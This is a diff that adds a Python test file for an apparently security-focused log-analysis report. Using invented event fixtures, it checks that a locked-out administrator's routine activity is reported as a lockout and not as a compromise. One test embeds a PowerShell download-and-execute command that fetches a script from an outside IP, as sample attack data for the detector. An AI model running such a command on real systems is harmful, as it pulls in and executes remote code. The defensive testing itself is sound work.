@@ -1,0 +1,118 @@
+"""A case about an ordinary administrator whose account the sign-in server locked out: the report is about the
+lockout, and the account's daily work is neither a list of detections nor a compromise. Invented fixtures only."""
+import json
+import sys
+import unittest
+from pathlib import Path
+
+sys.path.insert(0, str(Path(__file__).resolve().parents[1]))
+
+from relevance_case import T0, _win_4624, _win_4625, _win_4688  # noqa: E402
+from test_relevance import APP, Case  # noqa: E402
+
+HOUR = 3600
+
+
+def special(t, host, acct, lid):
+    return {"_time": str(t), "index": "sec", "sourcetype": "xmlwineventlog", "host": host,
+            "_raw": f"<Event><System><EventID>4672</EventID><Computer>{host}</Computer></System><EventData>"
+                    f"<Data Name='SubjectUserName'>{acct}</Data><Data Name='SubjectDomainName'>CORP</Data>"
+                    f"<Data Name='SubjectLogonId'>{lid}</Data><Data Name='PrivilegeList'>SeDebugPrivilege</Data>"
+                    f"</EventData></Event>"}
+
+
+def lockout(t, acct, ip="198.51.100.7", count=5, xml=True, result="Failure"):
+    """The sign-in server's own lockout notice, as its public documentation shows it: XML or key=value."""
+    fields = [("AuditType", "ExtranetLockout"), ("AuditResult", result), ("FailureType", "ExtranetLockoutError"),
+              ("ErrorCode", "AccountRestrictedAudit"), ("UserId", f"CORP\\{acct}"), ("NetworkLocation", "Extranet"),
+              ("IpAddress", f"{ip},192.0.2.1"), ("CurrentBadPasswordCount", count), ("ConfigBadPasswordCount", 5)]
+    head = "<AuditBase xsi:type=\"ExtranetLockoutAudit\"> "
+    if xml:
+        body = (head + "".join(f"<{k}>{v}</{k}>" for k, v in fields)).replace("<", "&lt;").replace(">", "&gt;")
+        raw = ("<Event><System><Provider Name='AD FS Auditing'/><EventID>1210</EventID>"
+               "<Computer>login-01.corp.example</Computer><Security UserID='CORP\\svc-login$'/></System>"
+               f"<EventData><Data>{body}</Data></EventData></Event>")
+    else:
+        raw = ("Name='AD FS Auditing' EventID=1210 Computer=login-01.corp.example UserID='CORP\\svc-login$' " + head
+               + " ".join(f"{k}='{v}'" for k, v in fields))
+    return {"_time": str(t), "index": "sec", "sourcetype": "xmlwineventlog", "host": "login-01.corp.example", "_raw": raw}
+
+
+def request(t, st, n, acct, status=200):
+    return {"_time": str(t), "index": "web", "sourcetype": st, "host": f"{st[-3:]}-01.corp.example",
+            "_raw": json.dumps({"correlation_id": f"01HX{n:022d}", "service": st[-3:], "username": acct,
+                                "method": "GET", "path": "/projects", "status": status})}
+
+
+def daily_work(acct="jdoe"):
+    rows = []
+    for d in range(4):
+        for i in range(12):
+            t, host, lid = T0 + d * 24 * HOUR + i * 600, f"srv-{i:02d}.corp.example", f"0x{d:02x}{i:04x}"
+            rows += [_win_4624(t, host, acct, "192.0.2.10", "ws-01", lid), special(t, host, acct, lid),
+                     _win_4688(t + 5, host, acct, "0x1a0", "0x10", lid, "cmd.exe /c dir")]
+    for n in range(40):
+        t = T0 + n * 1800
+        rows += [request(t, "corp:gateway", n, acct), request(t + 1, "corp:backend", n, acct, 500 if n % 10 == 0 else 200)]
+    return rows
+
+
+def mistyped(t, n, acct="jdoe"):
+    return [_win_4625(t + 20 * i, APP, acct, "192.0.2.10", "ws-01", "0xc000006a") for i in range(n)] \
+        + [_win_4624(t + 20 * n + 5, APP, acct, "192.0.2.44", "ws-02")]
+
+
+def lockouts(**kw):
+    """Two bursts, of 90 and 45 minutes."""
+    return [lockout(T0 + 50 * HOUR + i * 20, "jdoe", **kw) for i in range(270)] \
+        + [lockout(T0 + 62 * HOUR + i * 30, "jdoe", **kw) for i in range(90)]
+
+
+class OrdinaryAccountTest(Case):
+    def opening(self, md):
+        return md.split("## What happened")[1].split("### Most likely scenario")[0]
+
+    def test_the_report_is_about_the_lockout_and_calls_nothing_a_compromise(self):
+        for xml in (True, False):
+            with self.subTest(xml=xml):
+                _, _, ep, md = self.report(["jdoe"], daily_work() + mistyped(T0 + 49 * HOUR, 4) + lockouts(xml=xml))
+                opening = self.opening(md)
+                self.assertIn("The sign-in server refused 360 sign-ins of jdoe as locked out", opening)
+                self.assertIn("in 2 bursts", opening)
+                self.assertIn("198.51.100.7", opening)
+                self.assertIn("4 other logons failed on a wrong password", opening)
+                self.assertEqual(self.snap["behaviour"]["lead"]["kind"], "refused_account")
+                self.assertNotIn("ompromise activity", md)
+                self.assertNotIn("no account was locked", md)
+
+    def test_daily_work_is_counted_once_and_is_no_detection(self):
+        res, _, ep, md = self.report(["jdoe"], daily_work() + mistyped(T0 + 49 * HOUR, 4))
+        self.assertEqual([t for t in self.titles(ep) if "correlation_id" in t or "privileges" in t
+                          or "failed attempts" in t], [])
+        line = next(x for x in md.splitlines() if x.startswith("Ordinary activity"))
+        self.assertIn("40 application requests followed from one service to another, 4 of them failing", line)
+        self.assertRegex(line, r"administrator logons on 12 hosts")
+        rules = [f["rule"] for f in res["all_findings"]]             # the workbook keeps every one
+        self.assertEqual(rules.count("tracing.chain") + rules.count("tracing.failure"), 40)
+        self.assertNotIn("ompromise activity", md)
+        self.assertIn("No evidence of compromise", md)
+        self.assertIn("; 3 sources read; ", md)                      # those whose events were only counted too
+        self.assertNotIn("failed attempts", self.opening(md))
+
+    def test_guessing_before_a_logon_is_still_high(self):
+        *_, ep, md = self.report(["jdoe"], daily_work() + mistyped(T0 + 49 * HOUR, 15))
+        self.assertIn("Logon after failed attempts", self.titles(ep))
+
+    def test_a_real_attack_is_still_one(self):
+        shell = _win_4688(T0 + 49 * HOUR, APP, "jdoe", "0x1b0", "0x10", "0x99",
+                          "powershell -c \"IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a.ps1')\"")
+        self.report(["jdoe"], daily_work() + [shell])
+        self.assertEqual(self.snap["behaviour"]["lead"]["kind"], "compromise")
+
+    def test_a_notice_about_somebody_else_is_not_the_accounts(self):
+        *_, md = self.report(["jdoe"], daily_work() + [lockout(T0 + 50 * HOUR + i * 20, "kate") for i in range(50)])
+        self.assertNotIn("sign-in server refused", md)
+
+
+if __name__ == "__main__":
+    unittest.main()
